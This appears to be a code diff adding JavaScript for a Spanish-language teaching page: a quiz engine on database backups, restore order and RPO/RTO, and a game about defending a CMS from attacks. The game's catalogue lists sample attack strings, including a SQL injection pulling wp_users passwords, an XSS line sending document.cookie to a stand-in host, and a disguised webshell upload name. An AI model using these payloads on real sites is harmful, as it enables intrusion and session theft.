+    function crearEvaluacion(cfg) {
+      const raiz = document.getElementById(cfg.raiz);
+      const items = cfg.items;
+      const total = items.length * 10;
+      const letras = 'ABCD';
+      const sinEtiquetas = h => String(h).replace(/<[^>]+>/g, '');
+      const esc = s => String(s).replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+      const nuevo = fase => ({ fase, idx: 0, resultados: [], selPadre: null, selDias: [], selOrden: [], aviso: '' });
+      let st = nuevo('inicio');
+
+      const nota = () => st.resultados.reduce((a, r) => a + r.puntos, 0);
+      const bloques = [...new Set(items.map(it => it.bloque))];
+
+      function pintar() {
+        const hud = `<div class="hud"><span class="pill">Nota: <strong>${nota()}</strong> / ${total}</span><span class="pill">Avance: <strong>${st.resultados.length}</strong> / ${items.length}</span></div>`;
+        let cuerpo;
+        if (st.fase === 'inicio') cuerpo = pantallaInicio();
+        else if (st.fase === 'jugando') cuerpo = pantallaItem();
+        else cuerpo = pantallaFinal();
+        raiz.innerHTML = `<div class="juego-barra"><span class="juego-titulo">🎮 ${cfg.titulo}</span>${hud}</div><div class="juego-cuerpo">${cuerpo}</div>`;
+      }
+
+      function pantallaInicio() {
+        const caja = bloques.map(b => {
+          const n = items.filter(it => it.bloque === b).length;
+          return `<div class="ev-bloque"><strong>${b}</strong><small>${n} ítems · ${n * 10} pts</small></div>`;
+        }).join('');
+        return `<div class="pantalla-centro"><h4>${cfg.titulo}</h4><p>${cfg.descripcion}</p><div class="ev-bloques">${caja}</div><button class="btn btn-pri" data-acc="iniciar">🚀 Comenzar evaluación</button></div>`;
+      }
+
+      function pantallaItem() {
+        const it = items[st.idx];
+        const hecho = st.resultados[st.idx];
+        const ultimo = st.idx === items.length - 1;
+        const pct = Math.round((st.resultados.length / items.length) * 100);
+        let html = `<div class="progreso"><div style="width:${pct}%"></div></div>`;
+        html += `<div class="instruccion"><strong>Ítem ${st.idx + 1} de ${items.length} · ${it.bloque}.</strong> ${it.instruccion || 'Elige una sola respuesta.'}</div>`;
+
+        if (it.tipo === 'quiz') {
+          html += `<p class="pregunta">${it.q}</p><div class="opciones">` + it.opts.map((o, i) => {
+            let c = 'opcion';
+            if (hecho) { if (i === it.ans) c += ' correcta'; else if (hecho.elegido === i) c += ' incorrecta'; }
+            return `<button class="${c}" data-acc="opcion" data-i="${i}" ${hecho ? 'disabled' : ''}>${letras[i]}. ${o}</button>`;
+          }).join('') + `</div>`;
+        }
+
+        if (it.tipo === 'cadena') {
+          html += `<p class="pregunta">${it.q}</p><div class="semana">` + DIAS.map((d, i) => {
+            let c = 'dia';
+            if (hecho) { if (it.correctos.includes(i)) c += ' usado'; else if (hecho.elegido.includes(i)) c += ' error'; }
+            else if (st.selDias.includes(i)) c += ' marcado';
+            const falla = i === it.falla ? '<small>💥 falla</small>' : '';
+            const existe = i <= it.falla;
+            return `<button class="${c}${existe ? '' : ' inutil'}" data-acc="dia" data-d="${i}" ${hecho || !existe ? 'disabled' : ''}><b>${d}</b><span class="tipo ${it.estrategia[i]}">${NOMBRE_TIPO[it.estrategia[i]]}</span>${falla}</button>`;
+          }).join('') + `</div>`;
+          if (!hecho) html += `<button class="btn btn-pri" data-acc="comprobar">Comprobar selección</button>`;
+        }
+
+        if (it.tipo === 'ordenar') {
+          const titulo = id => it.tarjetas.find(t => t.id === id).titulo;
+          html += `<p class="pregunta">${it.q}</p><div class="ev-tarjetas">` + it.tarjetas.map(t => {
+            let cl = 'ev-tarjeta', marca = '';
+            if (hecho) {
+              const pos = it.orden.indexOf(t.id);
+              if (pos >= 0) { cl += ' ok'; marca = `<span class="ev-num">${pos + 1}°</span>`; }
+              else { cl += ' sobra'; marca = '<span class="tag-err">No se usa</span>'; }
+            } else {
+              const pos = st.selOrden.indexOf(t.id);
+              if (pos >= 0) { cl += ' elegida'; marca = `<span class="ev-num">${pos + 1}°</span>`; }
+            }
+            return `<button class="${cl}" data-acc="tarjeta" data-id="${t.id}" ${hecho ? 'disabled' : ''}><div class="ev-tarjeta-cab ${t.tipo}"><span>${t.titulo}</span>${marca}</div>${t.filas.map(f => `<div class="ev-fila"><span>${f[0]}</span><span>${f[1]}</span></div>`).join('')}</button>`;
+          }).join('') + `</div>`;
+          const sec = hecho ? hecho.elegido : st.selOrden;
+          html += `<div class="ev-cadena">${sec.length ? (hecho ? 'Tu orden: ' : 'Cadena: ') + sec.map((id, k) => `<span class="ev-eslabon">${k + 1}° ${titulo(id)}</span>`).join(' → ') : 'Haz clic en las tarjetas en el orden en que las aplicarías...'}</div>`;
+          if (!hecho) html += `<div class="ev-acciones"><button class="btn btn-pri" data-acc="comprobar-orden" ${st.selOrden.length ? '' : 'disabled'}>Comprobar orden</button><button class="btn btn-sec" data-acc="borrar-orden">Borrar selección</button></div>`;
+        }
+
+        if (it.tipo === 'conectar') {
+          const col = (c, i, lado) => {
+            let cl = 'ev-col';
+            if (hecho) {
+              if (c.meta) cl += ' ok';
+              else if ((lado === 'padre' && hecho.elegido.p === i) || (lado === 'hija' && hecho.elegido.h === i)) cl += ' mal';
+            } else if (lado === 'padre' && st.selPadre === i) cl += ' sel';
+            return `<button class="${cl}" data-acc="col" data-lado="${lado}" data-i="${i}" ${hecho ? 'disabled' : ''}><span>${c.n}</span><small>${c.t}</small></button>`;
+          };
+          const cable = hecho ? (hecho.ok ? '<span class="tag-ok">+10 pts</span>' : '<span class="tag-err">0 pts</span>') : 'PK → FK';
+          html += `<p class="pregunta">${it.q}</p><div class="ev-conectar">
+            <div class="ev-tabla"><div class="ev-tabla-cab padre">🔑 ${it.padre.nombre} · padre</div>${it.padre.cols.map((c, i) => col(c, i, 'padre')).join('')}</div>
+            <div class="ev-cable">${cable}<div>⟶</div></div>
+            <div class="ev-tabla"><div class="ev-tabla-cab hija">🔗 ${it.hija.nombre} · ${it.hija.rol}</div>${it.hija.cols.map((c, i) => col(c, i, 'hija')).join('')}</div>
+          </div>`;
+        }
+
+        if (it.tipo === 'inspector') {
+          html += cfg.tablasInspector + `<div class="ev-escenario">${it.contexto}<div class="ev-sql">${esc(it.sql)}</div></div>
+            <div class="ev-decidir"><button class="btn btn-ok" data-acc="decidir" data-v="1" ${hecho ? 'disabled' : ''}>✅ Permitir la operación</button><button class="btn btn-err" data-acc="decidir" data-v="0" ${hecho ? 'disabled' : ''}>🚫 Rechazar (error)</button></div>`;
+        }
+
+        if (st.aviso) html += `<div class="retro ver err"><span>${st.aviso}</span></div>`;
+        if (hecho) {
+          html += `<div class="retro ver ${hecho.ok ? 'ok' : 'err'}"><span>${hecho.ok ? '✅ ¡Correcto! (+10 pts)' : '❌ Incorrecto (0 pts).'} ${it.explica}</span><button class="btn btn-pri" data-acc="siguiente">${ultimo ? 'Ver nota final →' : 'Siguiente →'}</button></div>`;
+        }
+        return html;
+      }
+
+      function pantallaFinal() {
+        const n = nota();
+        const valoracion = n >= 90 ? 'Sobresaliente' : n >= 70 ? 'Muy bien: aprobado' : n >= 50 ? 'Regular: en proceso' : 'Insuficiente: hay que repasar';
+        const desglose = bloques.map(b => {
+          const its = items.filter(it => it.bloque === b);
+          const pts = st.resultados.filter(r => r.bloque === b).reduce((a, r) => a + r.puntos, 0);
+          return `<div class="ev-bloque"><small>${b}</small><strong>${pts} / ${its.length * 10} pts</strong></div>`;
+        }).join('');
+        const filas = st.resultados.map((r, i) => `<tr><td>${i + 1}</td><td>${esc(r.desc)}</td><td>${esc(sinEtiquetas(r.resp))}</td><td>${esc(sinEtiquetas(r.correcta))}</td><td class="${r.ok ? 'tag-ok' : 'tag-err'}">${r.puntos} / 10</td></tr>`).join('');
+        return `<div class="pantalla-centro"><h4>Resultado de la evaluación</h4><div class="nota-final">${n}<small> / ${total}</small></div><p>${valoracion}</p></div>
+          <div class="ev-bloques">${desglose}</div>
+          <div class="tabla-scroll"><table class="tabla-res"><thead><tr><th>#</th><th>Ítem</th><th>Tu respuesta</th><th>Respuesta correcta</th><th>Puntos</th></tr></thead><tbody>${filas}</tbody></table></div>
+          <div style="text-align:center"><button class="btn btn-pri" data-acc="reiniciar">↻ Volver a intentar</button></div>`;
+      }
+
+      raiz.addEventListener('click', e => {
+        const b = e.target.closest('[data-acc]');
+        if (!b || b.disabled) return;
+        const acc = b.dataset.acc;
+        const it = items[st.idx];
+        const registrar = (ok, elegido, resp, correcta) => {
+          st.resultados[st.idx] = { ok, elegido, resp, correcta, puntos: ok ? 10 : 0, bloque: it.bloque, desc: it.desc };
+        };
+        st.aviso = '';
+
+        if (acc === 'iniciar' || acc === 'reiniciar') {
+          st = nuevo('jugando');
+        } else if (acc === 'siguiente') {
+          st.idx++;
+          st.selPadre = null;
+          st.selDias = [];
+          st.selOrden = [];
+          if (st.idx >= items.length) st.fase = 'final';
+        } else if (acc === 'opcion') {
+          const i = Number(b.dataset.i);
+          registrar(i === it.ans, i, `${letras[i]}. ${it.opts[i]}`, `${letras[it.ans]}. ${it.opts[it.ans]}`);
+        } else if (acc === 'dia') {
+          const d = Number(b.dataset.d);
+          const pos = st.selDias.indexOf(d);
+          if (pos >= 0) st.selDias.splice(pos, 1); else st.selDias.push(d);
+        } else if (acc === 'comprobar') {
+          if (!st.selDias.length) { st.aviso = 'Selecciona al menos un respaldo antes de comprobar.'; pintar(); return; }
+          const sel = [...st.selDias].sort((a, b2) => a - b2);
+          const ok = sel.length === it.correctos.length && sel.every((d, k) => d === it.correctos[k]);
+          registrar(ok, sel, sel.map(d => DIAS[d]).join(', '), it.correctos.map(d => DIAS[d]).join(', '));
+        } else if (acc === 'tarjeta') {
+          const id = b.dataset.id;
+          const pos = st.selOrden.indexOf(id);
+          if (pos >= 0) st.selOrden.splice(pos, 1); else st.selOrden.push(id);
+        } else if (acc === 'borrar-orden') {
+          st.selOrden = [];
+        } else if (acc === 'comprobar-orden') {
+          const sel = [...st.selOrden];
+          const ok = sel.length === it.orden.length && sel.every((id, k) => id === it.orden[k]);
+          const nombre = id => it.tarjetas.find(t => t.id === id).titulo;
+          registrar(ok, sel, sel.map(nombre).join(' → '), it.orden.map(nombre).join(' → '));
+        } else if (acc === 'col') {
+          const i = Number(b.dataset.i);
+          if (b.dataset.lado === 'padre') {
+            st.selPadre = i;
+          } else if (st.selPadre === null) {
+            st.aviso = '💡 Primero elige una columna en la tabla padre (izquierda).';
+          } else {
+            const p = it.padre.cols[st.selPadre];
+            const h = it.hija.cols[i];
+            registrar(Boolean(p.meta && h.meta), { p: st.selPadre, h: i }, `${it.padre.nombre}.${p.n} → ${it.hija.nombre}.${h.n}`, it.esperado);
+          }
+        } else if (acc === 'decidir') {
+          const v = b.dataset.v === '1';
+          registrar(v === it.valido, v, v ? 'Permitir' : 'Rechazar', it.valido ? 'Permitir' : 'Rechazar');
+        }
+        pintar();
+      });
+
+      pintar();
+    }
+
+    /* ===== Tema 1: diagrama de restauración ===== */
+    (() => {
+      const DIAS_LARGO = ['domingo', 'lunes', 'martes', 'miércoles', 'jueves', 'viernes', 'sábado'];
+      const estrategias = {
+        completo: { tipos: Array(7).fill('completo'), texto: 'Restaurar es lo más simple, pero cada noche se copia la base entera: es la opción que más espacio y tiempo consume.' },
+        incremental: { tipos: ['completo', ...Array(6).fill('incremental')], texto: 'Cada noche se copia muy poco, pero hay que aplicar toda la cadena en orden. Si uno de los incrementales se daña, los siguientes ya no sirven.' },
+        diferencial: { tipos: ['completo', ...Array(6).fill('diferencial')], texto: 'Solo hacen falta dos archivos, aunque cada diferencial es más grande que el anterior hasta el próximo completo.' }
+      };
+      let actual = 'incremental';
+      let falla = 4;
+      const semana = document.getElementById('t1-semana');
+      const detalle = document.getElementById('t1-detalle');
+
+      function necesarios(e, d) {
+        if (e === 'completo') return [d];
+        if (e === 'incremental') return Array.from({ length: d + 1 }, (_, i) => i);
+        return d === 0 ? [0] : [0, d];
+      }
+
+      function pintar() {
+        const tipos = estrategias[actual].tipos;
+        const usar = necesarios(actual, falla);
+        semana.innerHTML = DIAS.map((d, i) => {
+          let c = 'dia';
+          if (usar.includes(i)) c += ' usado'; else c += ' inutil';
+          return `<button class="${c}" data-d="${i}"><b>${d}</b><span class="tipo ${tipos[i]}">${NOMBRE_TIPO[tipos[i]]}</span>${i === falla ? '<small>💥 falla</small>' : ''}</button>`;
+        }).join('');
+        const lista = usar.map(i => `${NOMBRE_TIPO[tipos[i]].toLowerCase()} del ${DIAS_LARGO[i]}`).join(' + ');
+        detalle.innerHTML = `<strong>El servidor falla después del respaldo del ${DIAS_LARGO[falla]}.</strong> Necesitas ${usar.length} ${usar.length === 1 ? 'archivo' : 'archivos'}: ${lista}. ${estrategias[actual].texto}`;
+      }
+
+      semana.addEventListener('click', e => {
+        const b = e.target.closest('.dia');
+        if (!b) return;
+        falla = Number(b.dataset.d);
+        pintar();
+      });
+      document.querySelectorAll('#t1-estrategias .chip').forEach(chip => chip.addEventListener('click', () => {
+        document.querySelectorAll('#t1-estrategias .chip').forEach(c => c.classList.remove('activo'));
+        chip.classList.add('activo');
+        actual = chip.dataset.estr;
+        pintar();
+      }));
+      pintar();
+    })();
+
+    /* ===== Tema 1: evaluación ===== */
+    crearEvaluacion({
+      raiz: 't1-juego',
+      titulo: 'Misión: recuperar la base',
+      descripcion: 'Eres el responsable de los datos de una tienda en línea. Demuestra que sabes respaldar, restaurar en el orden correcto y actuar ante un desastre.',
+      items: [
+        { tipo: 'quiz', bloque: 'Conceptos', desc: 'Qué es restaurar',
+          q: '¿Qué significa restaurar una base de datos?',
+          opts: ['Borrar los datos viejos para liberar espacio', 'Usar un respaldo para devolver la base al estado en que estaba cuando se hizo', 'Copiar la base a otro servidor cada noche', 'Optimizar las tablas para que sean más rápidas'],
+          ans: 1, explica: 'Restaurar es el proceso inverso al respaldo: se toma la copia y se recupera el estado de ese momento.' },
+        { tipo: 'quiz', bloque: 'Conceptos', desc: 'Respaldo incremental',
+          q: '¿Qué tipo de respaldo copia solo lo que cambió desde el último respaldo, sea del tipo que sea?',
+          opts: ['Completo', 'Diferencial', 'Incremental', 'Espejo'],
+          ans: 2, explica: 'El incremental guarda únicamente los cambios desde el respaldo anterior; por eso es el más liviano.' },
+        { tipo: 'quiz', bloque: 'Conceptos', desc: 'Respaldo diferencial',
+          q: 'Un respaldo diferencial copia todos los cambios hechos desde...',
+          opts: ['El último respaldo completo', 'El último respaldo incremental', 'La creación de la base de datos', 'La última hora'],
+          ans: 0, explica: 'El diferencial siempre se mide contra el último completo; por eso crece cada día hasta el siguiente completo.' },
+        { tipo: 'quiz', bloque: 'Conceptos', desc: 'Regla 3-2-1',
+          q: '¿Qué dice la regla 3-2-1 de los respaldos?',
+          opts: ['3 respaldos al día, 2 por semana y 1 al mes', '3 copias, en 2 medios distintos y 1 fuera del lugar', '3 servidores, 2 discos y 1 nube', 'Guardar los respaldos 3 años, 2 meses y 1 día'],
+          ans: 1, explica: 'Tres copias, en dos medios diferentes y una fuera del sitio: así un incendio o un robo no se lleva todo.' },
+        { tipo: 'ordenar', bloque: 'Simulador de recuperación', desc: 'Orden con respaldos incrementales',
+          instruccion: 'Haz clic en las tarjetas en el orden exacto de restauración y pulsa «Comprobar orden».',
+          q: 'El servidor cayó el jueves por la noche. ¿En qué orden se restauran los archivos para no perder información?',
+          tarjetas: [
+            { id: 'i2', tipo: 'incremental', titulo: 'Miércoles · Incremental 2', filas: [['Archivo', 'inc_miercoles.sql'], ['Tamaño', '3.2 GB'], ['Contenido', 'Cambios del miércoles']] },
+            { id: 'f', tipo: 'completo', titulo: 'Lunes · Completo', filas: [['Archivo', 'full_lunes.sql'], ['Tamaño', '120 GB'], ['Contenido', 'Base íntegra']] },
+            { id: 'i3', tipo: 'incremental', titulo: 'Jueves · Incremental 3', filas: [['Archivo', 'inc_jueves.sql'], ['Tamaño', '4.1 GB'], ['Contenido', 'Cambios del jueves']] },
+            { id: 'i1', tipo: 'incremental', titulo: 'Martes · Incremental 1', filas: [['Archivo', 'inc_martes.sql'], ['Tamaño', '2.8 GB'], ['Contenido', 'Cambios del martes']] }
+          ],
+          orden: ['f', 'i1', 'i2', 'i3'],
+          explica: 'Primero el completo del lunes y luego todos los incrementales en orden: martes → miércoles → jueves.' },
+        { tipo: 'ordenar', bloque: 'Simulador de recuperación', desc: 'Diferencial + incremental (descartar el obsoleto)',
+          instruccion: 'Elige solo los archivos necesarios, en orden, y pulsa «Comprobar orden». Uno de ellos sobra.',
+          q: 'El servidor falló el viernes. ¿Qué archivos se aplican y en qué orden?',
+          tarjetas: [
+            { id: 'd1', tipo: 'diferencial', titulo: 'Martes · Diferencial 1', filas: [['Archivo', 'dif_martes.bak'], ['Tamaño', '8 GB'], ['Contiene', 'Cambios dom → mar']] },
+            { id: 'f', tipo: 'completo', titulo: 'Domingo · Completo', filas: [['Archivo', 'full_domingo.bak'], ['Tamaño', '200 GB'], ['Contiene', 'Copia base']] },
+            { id: 'inc', tipo: 'incremental', titulo: 'Viernes · Incremental', filas: [['Archivo', 'inc_viernes.bak'], ['Tamaño', '3 GB'], ['Contiene', 'Cambios del viernes']] },
+            { id: 'd2', tipo: 'diferencial', titulo: 'Jueves · Diferencial 2', filas: [['Archivo', 'dif_jueves.bak'], ['Tamaño', '19 GB'], ['Contiene', 'Cambios dom → jue']] }
+          ],
+          orden: ['f', 'd2', 'inc'],
+          explica: 'El diferencial del martes sobra: el del jueves ya acumula todos los cambios desde el domingo. Orden: completo → diferencial del jueves → incremental del viernes.' },
+        { tipo: 'ordenar', bloque: 'Simulador de recuperación', desc: 'Protocolo ante ransomware',
+          instruccion: 'Haz clic en los tres pasos en el orden correcto y pulsa «Comprobar orden».',
+          q: 'Un ransomware cifró el servidor principal y los discos conectados a él. ¿Cuál es el orden correcto para recuperar la operación?',
+          tarjetas: [
+            { id: 'v', tipo: 'completo', titulo: 'Validar y restaurar en limpio', filas: [['Acción', 'Verificar el hash'], ['Destino', 'Servidor nuevo'], ['Objetivo', 'Restaurar sin malware']] },
+            { id: 'a', tipo: 'accion', titulo: 'Aislar el servidor infectado', filas: [['Acción', 'Desconectar de la red'], ['Prioridad', 'Contención inmediata'], ['Objetivo', 'Frenar la propagación']] },
+            { id: 'o', tipo: 'diferencial', titulo: 'Obtener la copia externa', filas: [['Origen', 'Nube, fuera del sitio'], ['Regla', '3-2-1'], ['Estado', 'Intacta y cifrada']] }
+          ],
+          orden: ['a', 'o', 'v'],
+          explica: 'Nunca se restaura sobre un servidor infectado: primero se aísla, luego se trae la copia externa (la "1" de la regla 3-2-1) y al final se valida y restaura en un equipo limpio.' },
+        { tipo: 'quiz', bloque: 'Casos prácticos', desc: 'Comando mysqldump',
+          q: '¿Qué comando crea un respaldo de la base <code>tienda</code> en MySQL?',
+          opts: ['<code>mysql -u root -p tienda &lt; tienda.sql</code>', '<code>mysqldump -u root -p tienda &gt; tienda.sql</code>', '<code>DROP DATABASE tienda;</code>', '<code>mysqldump -u root -p &lt; tienda.sql</code>'],
+          ans: 1, explica: '<code>mysqldump</code> con <code>&gt;</code> guarda la base en un archivo. Con <code>mysql</code> y <code>&lt;</code> se restaura.' },
+        { tipo: 'quiz', bloque: 'Casos prácticos', desc: 'DELETE sin WHERE y pérdida de datos',
+          q: 'A las 10:00 alguien ejecuta un DELETE sin WHERE. El último respaldo es de anoche a las 23:00. Si restauras ese respaldo, ¿qué se pierde?',
+          opts: ['Nada, se recupera todo', 'Toda la base de datos', 'Los cambios hechos entre las 23:00 y las 10:00', 'Solo la tabla afectada'],
+          ans: 2, explica: 'El respaldo devuelve la base a las 23:00: todo lo que pasó después se pierde. Eso es justamente lo que mide el RPO.' },
+        { tipo: 'quiz', bloque: 'Casos prácticos', desc: 'Qué es el RTO',
+          q: 'La gerencia dice: "la tienda no puede estar caída más de 2 horas". ¿A qué concepto se refiere?',
+          opts: ['RTO: tiempo máximo para volver a funcionar', 'RPO: cantidad máxima de datos que se pueden perder', 'Regla 3-2-1', 'Respaldo diferencial'],
+          ans: 0, explica: 'El RTO (Recovery Time Objective) es el tiempo máximo que el sistema puede estar caído hasta recuperarse.' }
+      ]
+    });
+
+    /* ===== Tema 2: capas, auditoría y simulador ===== */
+    (() => {
+      const capas = [
+        ['Capa 1 · Cifrado en tránsito (HTTPS/TLS):', 'todo el tráfico entre el navegador y el servidor viaja cifrado. Así se evita que alguien en la misma red (por ejemplo, un wifi público) robe contraseñas o cookies de sesión.'],
+        ['Capa 2 · Firewall de aplicaciones (WAF):', 'filtra las peticiones HTTP antes de que lleguen al servidor y bloquea patrones conocidos de inyección SQL, XSS y bots que escanean sitios.'],
+        ['Capa 3 · Control de acceso:', 'verificación en dos pasos (2FA), límite de intentos fallidos y roles con el mínimo privilegio necesario (editor, autor) en lugar de dar permisos de administrador a todos.'],
+        ['Capa 4 · Núcleo, plugins y archivos:', 'actualizar siempre para cerrar vulnerabilidades conocidas, poner permisos restrictivos en los archivos de configuración y no permitir que se ejecute PHP en la carpeta de subidas.'],
+        ['Capa 5 · Base de datos:', 'usar consultas preparadas (parametrizadas) para que lo que escribe el usuario nunca se ejecute como SQL, y dar al usuario de la base solo los permisos que el CMS necesita.']
+      ];
+      const detalle = document.getElementById('t2-detalle');
+      const pintarCapa = i => { detalle.innerHTML = `<strong>${capas[i][0]}</strong> ${capas[i][1]}`; };
+      document.querySelectorAll('#t2-capas .t2-capa').forEach(btn => btn.addEventListener('click', () => {
+        document.querySelectorAll('#t2-capas .t2-capa').forEach(b => b.classList.remove('activo'));
+        btn.classList.add('activo');
+        pintarCapa(Number(btn.dataset.capa));
+      }));
+      pintarCapa(0);
+
+      const checks = document.querySelectorAll('#t2-checks input');
+      function medir() {
+        const marcados = [...checks].filter(c => c.checked).length;
+        const pct = Math.round((marcados / checks.length) * 100);
+        const barra = document.getElementById('t2-medidor');
+        const etiqueta = document.getElementById('t2-nivel');
+        barra.style.width = pct + '%';
+        let color = 'var(--err)', texto = 'Alto riesgo';
+        if (pct === 100) { color = 'var(--ok)'; texto = 'CMS protegido'; }
+        else if (pct > 40) { color = 'var(--warn)'; texto = 'Protección parcial'; }
+        barra.style.background = color;
+        etiqueta.style.color = color;
+        etiqueta.textContent = `${pct} % · ${texto}`;
+      }
+      checks.forEach(c => c.addEventListener('change', medir));
+      medir();
+    })();
+
+    (() => {
+      const raiz = document.getElementById('t2-juego');
+      const CATALOGO = [
+        { nombre: 'Inyección SQL en el buscador', payload: "GET /?s=' OR 1=1 UNION SELECT user_pass FROM wp_users--", solucion: 'WAF_SQLI', sev: 'CRÍTICO' },
+        { nombre: 'Plugin desactualizado', payload: 'POST /wp-content/plugins/formulario-viejo/upload.php', solucion: 'PARCHE', sev: 'ALTO' },
+        { nombre: 'Fuerza bruta contra el administrador', payload: "POST /wp-login.php · 480 intentos/min con el usuario 'admin'", solucion: 'DOS_PASOS', sev: 'ALTO' },
+        { nombre: 'Cross-Site Scripting (XSS)', payload: "COMENTARIO: <script>fetch('https://sitio-malo.com/?c='+document.cookie)<\/script>", solucion: 'XSS', sev: 'MEDIO' },
+        { nombre: 'Subida de webshell', payload: 'SUBIDA: puerta_trasera.php.jpg → /wp-content/uploads/', solucion: 'PERMISOS', sev: 'CRÍTICO' }
+      ];
+      const DEFENSAS = [
+        { cod: 'WAF_SQLI', t: '[1] Regla WAF + consultas preparadas', d: 'Bloquea la inyección SQL en formularios y URLs.' },
+        { cod: 'PARCHE', t: '[2] Actualizar el plugin vulnerable', d: 'Cierra fallas conocidas en plugins y temas viejos.' },
+        { cod: 'DOS_PASOS', t: '[3] 2FA + límite de intentos', d: 'Detiene la fuerza bruta contra el login.' },
+        { cod: 'XSS', t: '[4] Sanitizar entradas + cabecera CSP', d: 'Neutraliza scripts inyectados (XSS).' },
+        { cod: 'PERMISOS', t: '[5] Permisos estrictos + sin PHP en uploads', d: 'Frena la subida y ejecución de webshells.' }
+      ];
+      const esc = s => String(s).replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+      const $ = id => document.getElementById(id);
+      const inicial = () => ({ corriendo: false, hp: 100, puntos: 0, racha: 1, tiempo: 60, oleada: 1, amenazas: [], sel: null, sigId: 1, neutralizadas: 0 });
+      let st = inicial();
+      let bucle = null, generador = null;
+
+      raiz.innerHTML = `
+        <div class="juego-barra">
+          <span class="juego-titulo">🛡️ CMS Cyber-Defense</span>
+          <div class="hud">
+            <span class="pill">Oleada: <strong id="t2-oleada">1</strong></span>
+            <span class="pill">Puntos: <strong id="t2-puntos">0</strong></span>
+            <span class="pill">Racha: <strong id="t2-racha">x1</strong></span>
+            <span class="pill">Tiempo: <strong id="t2-tiempo">60 s</strong></span>
+          </div>
+        </div>
+        <div class="juego-cuerpo">
+          <div id="t2-inicio" class="pantalla-centro">
+            <h4>🚨 Alerta en el servidor CMS</h4>
+            <p>Eres el responsable de seguridad de turno y varios ataques golpean el sitio a la vez. <strong>Selecciona cada amenaza</strong> y aplica la <strong>contramedida exacta</strong> antes de que la integridad del servidor llegue a 0 %. Resiste 60 segundos.</p>
+            <div class="t2-pasos"><span>🎯 Clic en la amenaza</span><span>➔</span><span>⚡ Elige la defensa</span><span>➔</span><span>🔥 Mantén la racha</span></div>
+            <button class="btn btn-pri" data-t2="iniciar">🚀 Iniciar la defensa</button>
+          </div>
+          <div id="t2-partida" class="t2-juego-grid" hidden>
+            <div>
+              <div class="t2-integridad">
+                <span>Integridad del CMS: <span id="t2-hp-texto" style="color:var(--ok)">100 %</span></span>
+                <div class="t2-vida"><div id="t2-hp"></div></div>
+              </div>
+              <div class="t2-carril" id="t2-carril"></div>
+              <div class="t2-log" id="t2-log"></div>
+            </div>
+            <div>
+              <div style="font-size:.85rem; font-weight:700; color:var(--warn); margin-bottom:.6rem;">⚡ Contramedidas disponibles</div>
+              <div class="t2-defensas">${DEFENSAS.map(d => `<button class="t2-defensa" data-def="${d.cod}"><strong>${d.t}</strong><span>${d.d}</span></button>`).join('')}</div>
+              <p style="font-size:.78rem; color:var(--suave); text-align:center; margin-top:.8rem;">También puedes usar las teclas 1 a 5.</p>
+            </div>
+          </div>
+          <div id="t2-fin" class="pantalla-centro" hidden>
+            <h4 id="t2-fin-titulo"></h4>
+            <div class="nota-final"><span id="t2-fin-puntos">0</span><small> pts</small></div>
+            <p id="t2-fin-resumen"></p>
+            <button class="btn btn-pri" data-t2="iniciar">↻ Volver a jugar</button>
+          </div>
+        </div>`;
+
+      function mostrar(pantalla) {
+        $('t2-inicio').hidden = pantalla !== 'inicio';
+        $('t2-partida').hidden = pantalla !== 'partida';
+        $('t2-fin').hidden = pantalla !== 'fin';
+      }
+
+      function detener() {
+        st.corriendo = false;
+        clearInterval(bucle);
+        clearInterval(generador);
+      }
+
+      function log(msg, color = '#6b7280') {
+        const linea = document.createElement('div');
+        linea.style.color = color;
+        linea.textContent = `> ${msg}`;
+        $('t2-log').prepend(linea);
+      }
+
+      function hud() {
+        $('t2-oleada').textContent = st.oleada;
+        $('t2-puntos').textContent = st.puntos;
+        $('t2-racha').textContent = 'x' + st.racha;
+        $('t2-tiempo').textContent = st.tiempo + ' s';
+        const color = st.hp > 60 ? 'var(--ok)' : st.hp > 30 ? 'var(--warn)' : 'var(--err)';
+        $('t2-hp').style.width = st.hp + '%';
+        $('t2-hp').style.background = color;
+        $('t2-hp-texto').textContent = st.hp + ' %';
+        $('t2-hp-texto').style.color = color;
+      }
+
+      function pintarAmenazas() {
+        const carril = $('t2-carril');
+        if (!st.amenazas.length) {
+          carril.innerHTML = '<div class="t2-limpio">✓ Perímetro limpio. Vigilando el tráfico entrante...</div>';
+          return;
+        }
+        carril.innerHTML = st.amenazas.map(a => {
+          const resta = Math.max(0, 100 - (a.pasado / a.duracion) * 100);
+          const sel = a.id === st.sel;
+          return `<div class="t2-amenaza ${sel ? 'sel' : ''}" data-amenaza="${a.id}">
+            <div class="t2-amenaza-top"><span>${sel ? '🎯' : '⚠️'} ${a.nombre}</span><span class="t2-sev">[${a.sev}]</span></div>
+            <div class="t2-payload">${esc(a.payload)}</div>
+            <div class="t2-reloj"><div style="width:${resta}%"></div></div>
+          </div>`;
+        }).join('');
+      }
+
+      function aparecer() {
+        const base = CATALOGO[Math.floor(Math.random() * CATALOGO.length)];
+        const duracion = st.oleada === 1 ? 11 : st.oleada === 2 ? 9.5 : 8;
+        const a = { ...base, id: st.sigId++, duracion, pasado: 0 };
+        st.amenazas.push(a);
+        if (!st.sel) st.sel = a.id;
+        pintarAmenazas();
+      }
+
+      function sacudir() {
+        raiz.classList.remove('sacudir');
+        void raiz.offsetWidth;
+        raiz.classList.add('sacudir');
+      }
+
+      function iniciar() {
+        detener();
+        st = inicial();
+        st.corriendo = true;
+        mostrar('partida');
+        $('t2-log').innerHTML = '';
+        log('Defensa iniciada. Selecciona cada amenaza y aplica su contramedida.', '#0d9488');
+        aparecer();
+        hud();
+
+        let tic = 0;
+        bucle = setInterval(() => {
+          if (!st.corriendo) return;
+          tic++;
+          if (tic % 10 === 0) {
+            st.tiempo--;
+            if (st.tiempo === 40) { st.oleada = 2; log('⚠️ Oleada 2: el tráfico de ataque se intensifica', '#d97706'); }
+            if (st.tiempo === 20) { st.oleada = 3; log('🔥 Oleada 3: ataque masivo coordinado', '#dc2626'); }
+            if (st.tiempo <= 0) { terminar(true); return; }
+          }
+          for (let i = st.amenazas.length - 1; i >= 0; i--) {
+            const a = st.amenazas[i];
+            a.pasado += 0.1;
+            if (a.pasado >= a.duracion) {
+              st.hp = Math.max(0, st.hp - 20);
+              st.racha = 1;
+              log(`💥 Impacto: "${a.nombre}" comprometió el servidor (−20 %)`, '#dc2626');
+              sacudir();
+              if (st.sel === a.id) st.sel = null;
+              st.amenazas.splice(i, 1);
+              if (st.hp <= 0) { terminar(false); return; }
+            }
+          }
+          if (!st.sel && st.amenazas.length) st.sel = st.amenazas[0].id;
